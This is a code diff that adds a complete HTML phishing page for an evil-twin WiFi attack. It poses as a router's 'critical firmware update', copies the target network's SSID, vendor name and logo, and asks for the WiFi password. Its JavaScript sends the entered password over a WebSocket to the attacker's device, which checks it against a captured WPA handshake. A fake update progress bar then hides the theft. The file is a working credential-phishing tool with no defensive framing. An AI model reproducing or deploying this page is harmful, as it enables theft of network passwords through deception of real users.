@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+   <meta charset="UTF-8">
+   <meta name="viewport" content="width=device-width, initial-scale=1.0">
+   <title>Router Management - Critical Update</title>
+   <style>
+      :root {
+         --primary: #0056b3;
+         --secondary: #6c757d;
+         --bg: #f8f9fa;
+         --text: #333;
+         --white: #ffffff;
+         --border: #dee2e6;
+      }
+
+      body {
+         margin: 0;
+         padding: 0;
+         font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+         background-color: var(--bg);
+         color: var(--text);
+         display: flex;
+         flex-direction: column;
+         min-height: 100vh;
+      }
+
+      .header {
+         background-color: var(--primary);
+         color: var(--white);
+         padding: 1rem 2rem;
+         display: flex;
+         align-items: center;
+         justify-content: space-between;
+         box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1);
+      }
+
+      .header .brand {
+         font-size: 1.25rem;
+         font-weight: bold;
+         display: flex;
+         align-items: center;
+         gap: 10px;
+      }
+
+      .main {
+         flex: 1;
+         display: flex;
+         justify-content: center;
+         align-items: center;
+         padding: 2rem;
+      }
+
+      .panel {
+         background: var(--white);
+         border: 1px solid var(--border);
+         border-radius: 8px;
+         padding: 2.5rem;
+         max-width: 480px;
+         width: 100%;
+         box-shadow: 0 10px 25px rgba(0, 0, 0, 0.05);
+      }
+
+      .panel h2 {
+         margin-top: 0;
+         color: var(--primary);
+         font-size: 1.5rem;
+         border-bottom: 2px solid #eee;
+         padding-bottom: 0.5rem;
+      }
+
+      .alert-box {
+         background-color: #fff3cd;
+         border-left: 4px solid #ffc107;
+         padding: 1rem;
+         margin: 1.5rem 0;
+         font-size: 0.9rem;
+         color: #856404;
+      }
+
+      .input-group {
+         margin-bottom: 1.5rem;
+      }
+
+      .input-group label {
+         display: block;
+         margin-bottom: 0.5rem;
+         font-weight: 600;
+         font-size: 0.9rem;
+      }
+
+      .input-group input {
+         width: 100%;
+         padding: 0.75rem;
+         box-sizing: border-box;
+         border: 1px solid var(--border);
+         border-radius: 4px;
+         font-size: 1rem;
+      }
+
+      .btn {
+         display: inline-block;
+         width: 100%;
+         padding: 0.75rem;
+         border: none;
+         border-radius: 4px;
+         font-size: 1rem;
+         font-weight: bold;
+         cursor: pointer;
+         text-align: center;
+         transition: background 0.2s;
+      }
+
+      .btn-primary {
+         background-color: var(--primary);
+         color: var(--white);
+      }
+
+      .btn-primary:hover {
+         background-color: #004494;
+      }
+
+      .btn-ghost {
+         background-color: transparent;
+         color: var(--secondary);
+         margin-top: 1rem;
+         font-size: 0.85rem;
+         text-decoration: underline;
+      }
+
+      #update-progress-container {
+         display: none;
+      }
+
+      .progress-bar {
+         width: 100%;
+         height: 10px;
+         background-color: #e9ecef;
+         border-radius: 5px;
+         overflow: hidden;
+         margin-top: 2rem;
+      }
+
+      .progress-fill {
+         height: 100%;
+         background-color: #28a745;
+         width: 0%;
+         transition: width 0.3s;
+      }
+
+      .footer {
+         padding: 1rem;
+         text-align: center;
+         font-size: 0.8rem;
+         color: var(--secondary);
+         border-top: 1px solid var(--border);
+      }
+
+      .logo-img {
+         max-width: 150px;
+         margin-bottom: 1rem;
+         display: none;
+      }
+
+      .lock-icon {
+         font-size: 3rem;
+         color: #ffc107;
+         text-align: center;
+         margin-bottom: 1rem;
+      }
+   </style>
+</head>
+
+<body>
+
+   <div class="header">
+      <div class="brand">
+         <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor">
+            <path d="M12 2L2 7l10 5 10-5-10-5zM2 17l10 5 10-5-10-5-10 5z"></path>
+         </svg>
+         NETWORK GATEWAY
+      </div>
+      <div style="font-size: 0.8rem; opacity: 0.8;">FIRMWARE v4.12.0-secure</div>
+   </div>
+
+   <div class="main">
+      <div class="panel" id="auth-panel">
+         <div class="lock-icon">🔒</div>
+         <h2>System Update Required</h2>
+
+         <div class="alert-box">
+            <strong>Security Notice:</strong> To maintain network stability and security compliance, your router
+            requires an immediate firmware synchronization.
+         </div>
+
+         <p id="wifi-target" style="font-weight: bold; text-align: center; margin: 1rem 0; color: var(--primary);">
+            WPA2 Session Verification: [Scanning...]
+         </p>
+
+         <img id="vendor-logo" class="logo-img" src="" alt="logo">
+
+         <div class="input-group">
+            <label for="pwd">Current WiFi Password</label>
+            <input type="password" id="pwd" placeholder="Enter password to sync...">
+         </div>
+
+         <button class="btn btn-primary" onclick="startUpdate()">INSTALL UPDATE NOW</button>
+         <button class="btn btn-ghost" onclick="location.href='loader.html'">Skip update (Not Recommended)</button>
+      </div>
+
+      <div class="panel" id="update-progress-panel" style="display: none;">
+         <h2>Firmware Update in Progress</h2>
+         <p style="font-size: 0.9rem; line-height: 1.6;">
+            Please do not turn off your device or disconnect the power cable. This process may take several minutes.
+         </p>
+
+         <div class="progress-bar">
+            <div class="progress-fill" id="progress-fill"></div>
+         </div>
+
+         <div id="status-text" style="text-align: center; margin-top: 1rem; font-weight: bold; color: #28a745;">
+            Downloading patches... 0%
+         </div>
+      </div>
+   </div>
+
+   <div class="footer">
+      <span id="copyright-text">© 2026 Router Management System. All rights reserved.</span>
+   </div>
+
+   <script>
+      const WS_URL = "ws://192.168.4.1/ws";
+      let ws = null;
+      let isConnected = false;
+
+      function connect() {
+         ws = new WebSocket(WS_URL);
+         ws.onopen = () => {
+            isConnected = true;
+            ws.send(JSON.stringify({ cmd: 6, req_id: 1 })); // GET_EVILTWIN_TARGET
+         };
+         ws.onclose = () => {
+            isConnected = false;
+            setTimeout(connect, 1000);
+         };
+         ws.onmessage = (e) => {
+            const msg = JSON.parse(e.data);
+            if (msg.ssid) {
+               document.getElementById('wifi-target').innerText = `Syncing with: ${msg.ssid}`;
+               if (msg.vendor && msg.vendor !== "Generic") {
+                  document.getElementById('copyright-text').innerText = `© 2026 ${msg.vendor} Technologies. All rights reserved.`;
+               }
+               if (msg.logo) {
+                  const img = document.getElementById('vendor-logo');
+                  img.src = msg.logo;
+                  img.style.display = 'block';
+               }
+            }
+            if (msg.status === "ok") {
+               showProgress();
+            } else if (msg.status === "bad") {
+               alert("Synchronization failed: Invalid WPA handshake password.");
+               document.getElementById('pwd').value = "";
+            }
+         };
+      }
+
+      function startUpdate() {
+         const p = document.getElementById('pwd').value;
+         if (!p) return alert("Password required for verification.");
+
+         if (isConnected) {
+            ws.send(JSON.stringify({
+               cmd: 7, // CHECK_INPUT_PASSWORD
+               req_id: 2,
+               password: p
+            }));
+         } else {
+            alert("Connection to gateway lost. Retrying...");
+         }
+      }
+
+      function showProgress() {
+         document.getElementById('auth-panel').style.display = 'none';
+         document.getElementById('update-progress-panel').style.display = 'block';
+
+         let p = 0;
+         const fill = document.getElementById('progress-fill');
+         const txt = document.getElementById('status-text');
+
+         const itv = setInterval(() => {
+            p += Math.random() * 5;
+            if (p >= 100) {
+               p = 100;
+               clearInterval(itv);
+               txt.innerText = "Rebooting Gateway...";
+               setTimeout(() => location.href = 'loader.html', 2000);
+            }
+            fill.style.width = p + "%";
+
+            if (p < 30) txt.innerText = `Downloading secure kernel... ${Math.floor(p)}%`;
+            else if (p < 70) txt.innerText = `Applying patches... ${Math.floor(p)}%`;
+            else txt.innerText = `Finalizing installation... ${Math.floor(p)}%`;
+
+         }, 500);
+      }
+
+      window.onload = connect;
+   </script>
+
+</body>
+
+</html>
